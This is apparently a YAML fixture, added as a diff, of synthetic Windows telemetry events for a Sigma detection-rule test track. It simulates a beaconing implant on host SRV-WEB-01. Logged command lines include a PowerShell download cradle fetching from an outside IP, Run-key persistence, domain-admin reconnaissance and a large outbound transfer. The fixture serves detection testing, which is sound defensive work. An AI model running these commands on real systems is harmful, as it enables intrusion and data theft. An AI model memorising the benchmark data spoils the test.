@@ -1,0 +1,168 @@
+# Ataque atk-015: beaconing a un rango de IP distinto (spec B6 §5) —
+# la regla rota usa el modificador |cidr, que nuestro compilador no
+# soporta.
+#
+# 🔒 Dataset de la pista Sigma (B6). Contra benign-ruido se miden los
+# FP: los escaneres hablan con 10.0.9.x, nunca con 194.36.110.x.
+
+- id: ax-015-e01
+  ts: '2026-04-23T06:52:11Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\svchost.exe
+    pid: 1336
+  process:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+    cmdline: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe --sync
+  integrity: Medium
+- id: ax-015-e02
+  ts: '2026-04-23T06:52:14Z'
+  type: network_connection
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+  dst:
+    ip: 194.36.110.23
+    port: 443
+    hostname: node-sync-lb.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 448
+- id: ax-015-e03
+  ts: '2026-04-23T06:52:59Z'
+  type: network_connection
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+  dst:
+    ip: 194.36.110.23
+    port: 443
+    hostname: node-sync-lb.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 448
+- id: ax-015-e04
+  ts: '2026-04-23T06:53:41Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6177
+    cmdline: powershell.exe -nop -c (New-Object Net.WebClient).DownloadString('http://194.36.110.23/task')
+  integrity: Medium
+- id: ax-015-e05
+  ts: '2026-04-23T06:54:03Z'
+  type: file_create
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6177
+  file:
+    path: C:\ProgramData\Microsoft\EdgeUpdate\task.bin
+    name: task.bin
+- id: ax-015-e06
+  ts: '2026-04-23T06:54:47Z'
+  type: network_connection
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+  dst:
+    ip: 194.36.110.23
+    port: 443
+    hostname: node-sync-lb.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 448
+- id: ax-015-e07
+  ts: '2026-04-23T06:55:22Z'
+  type: registry_set
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+  registry:
+    key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+    value: EdgeSyncAgent
+    data: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+- id: ax-015-e08
+  ts: '2026-04-23T06:56:10Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 6233
+    cmdline: cmd.exe /c systeminfo & whoami /all
+  integrity: Medium
+- id: ax-015-e09
+  ts: '2026-04-23T06:57:04Z'
+  type: network_connection
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+  dst:
+    ip: 194.36.110.23
+    port: 443
+    hostname: node-sync-lb.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 448
+- id: ax-015-e10
+  ts: '2026-04-23T06:58:19Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+  process:
+    image: C:\Windows\System32\net.exe
+    pid: 6288
+    cmdline: net.exe group "Domain Admins" /domain
+  integrity: Medium
+- id: ax-015-e11
+  ts: '2026-04-23T06:59:33Z'
+  type: network_connection
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+  dst:
+    ip: 194.36.110.47
+    port: 8443
+    hostname: node-sync-lb.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 73728
+- id: ax-015-e12
+  ts: '2026-04-23T07:00:11Z'
+  type: file_create
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\ProgramData\Microsoft\EdgeUpdate\syncagent.exe
+    pid: 6120
+  file:
+    path: C:\ProgramData\Microsoft\EdgeUpdate\cache\stage.ps1
+    name: stage.ps1
